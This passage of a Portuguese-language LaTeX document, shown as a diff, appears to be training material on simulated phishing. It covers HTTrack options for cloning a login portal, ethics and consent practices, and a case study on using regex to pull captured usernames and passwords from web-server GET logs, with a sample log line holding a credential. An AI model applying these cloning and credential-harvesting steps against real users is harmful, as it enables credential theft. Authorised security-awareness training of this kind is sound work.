+    \item \textbf{Isolamento e Controle de Acesso}: Garantir que apenas usuários autorizados da simulação tenham acesso ao servidor, usando VPN ou rede interna restrita.
+    \item \textbf{Monitoramento e Registro}: Ativar logs detalhados para análise posterior do comportamento dos usuários durante o phishing simulado.
+    \item \textbf{Comunicação e Consentimento}: Informar os colaboradores sobre a simulação, objetivos e garantir consentimento prévio para evitar impactos legais.
+\end{itemize}
+\subsection{Comandos e Ajustes Relevantes no HTTrack}
+
+\begin{itemize}
+    \item \texttt{--depth=N} — Limita a profundidade do espelhamento para evitar downloads excessivos;
+    \item \texttt{--robots=0} — Ignorar restrições do arquivo \texttt{robots.txt}, se autorizado;
+    \item \texttt{--mirror} — Ativa o modo espelho completo para manter estrutura do site;
+    \item \texttt{--disable-security-limits} — Permite baixar arquivos maiores, se necessário;
+    \item Filtragem para baixar apenas tipos de arquivos essenciais: \texttt{--mime=text/html,image/jpeg,image/png,application/javascript}.
+\end{itemize}
+
+\subsection{Boas Práticas para Segurança e Ética}
+
+\begin{itemize}
+    \item Executar a simulação somente em ambientes restritos e isolados;
+    \item Não publicar as páginas clonadas em redes públicas;
+    \item Obter autorização formal dos responsáveis legais pelo portal e da organização;
+    \item Remover dados sensíveis e autenticações reais do conteúdo original;
+    \item Usar domínios e IPs fictícios para evitar confusão;
+    \item Informar e treinar os usuários após a simulação para aprendizado efetivo.
+\end{itemize}
+
+\subsection{Conclusão}
+
+A clonagem de páginas com HTTrack é uma técnica eficaz para criar ambientes realistas de phishing para treinamentos. A segurança do ambiente, o respeito à ética e a comunicação clara são elementos essenciais para o sucesso e legitimidade da simulação. Assim, é possível aumentar a resiliência da equipe contra ataques reais, minimizando riscos e impactos negativos.
+
+\section{Estudo de Caso 5 – Análise de Logs de Phishing\\Após uma campanha simulada, os logs de acesso à página clonada registraram entradas GET com dados sensíveis. Explique como utilizar expressões regulares para extrair as informações relevantes dos logs.}
+
+\subsection{Descrição do Contexto}
+
+Após a realização de uma campanha simulada de phishing utilizando uma página clonada, os logs do servidor web registraram diversas requisições HTTP do tipo GET contendo dados potencialmente sensíveis, como nomes de usuário, senhas ou outras informações pessoais enviadas como parâmetros na URL. A análise cuidadosa desses logs é fundamental para identificar o sucesso da campanha e os dados capturados.
+
+\subsection{Riscos e Desafios na Análise}
+
+\begin{itemize}
+    \item Grande volume de registros para analisar manualmente;
+    \item Variabilidade no formato das URLs e parâmetros;
+    \item Dados sensíveis podem estar codificados (URL encoded);
+    \item Necessidade de extrair somente informações relevantes sem falsos positivos.
+\end{itemize}
+
+\subsection{Uso de Expressões Regulares para Extração de Dados}
+
+Expressões regulares (regex) são ferramentas poderosas para identificar padrões textuais em grandes volumes de dados, como logs. Para extrair informações sensíveis das entradas GET nos logs, é necessário criar padrões que capturem os parâmetros e seus valores.
+
+\subsection{Passos para Extrair Informações com Regex}
+
+\begin{itemize}
+    \item \textbf{Identificar o padrão dos logs}: Um exemplo comum de linha de log é:
+    
+    192.168.1.10 - - [26/May/2025:14:30:10 +0000] "GET /login?user=joao\&pass=12345 HTTP/1.1" 200 512
+    
+    \item \textbf{Extrair dados com ferramentas}: Utilizar ferramentas como grep, sed, awk ou linguagens como Python para aplicar as regex e processar os dados.
+\end{itemize}
+
+\subsection{Exemplo Prático em Python}
+
+\begin{itemize}
+    \item Importar módulos re para regex e urllib.parse para decodificação.
+    \item Compilar a regex com os parâmetros sensíveis, ignorando maiúsculas e minúsculas.
+    \item Abrir o arquivo de log e iterar linha a linha.
+    \item Para cada linha, buscar todos os pares chave-valor que correspondem à regex.
+    \item Decodificar os valores extraídos e exibi-los para análise.
+\end{itemize}
+
+\subsection{Boas Práticas na Análise}
+
+\begin{itemize}
+    \item Validar e limpar os dados extraídos para evitar falsos positivos;
+    \item Garantir a confidencialidade dos dados sensíveis extraídos;
+    \item Documentar os padrões usados para futura auditoria;
+    \item Utilizar scripts automatizados para processamento em larga escala;
+    \item Correlacionar dados extraídos com outros indicadores de campanha para avaliação de impacto.
+\end{itemize}
+
+\subsection{Conclusão}
+
+A utilização de expressões regulares para extrair dados sensíveis de logs de phishing é essencial para compreender os resultados da campanha simulada. A construção de padrões precisos e o uso de ferramentas automatizadas permitem uma análise eficaz, rápida e segura, que contribui para aprimorar treinamentos e estratégias de defesa contra ataques reais.
+
+
+
+\end{document}
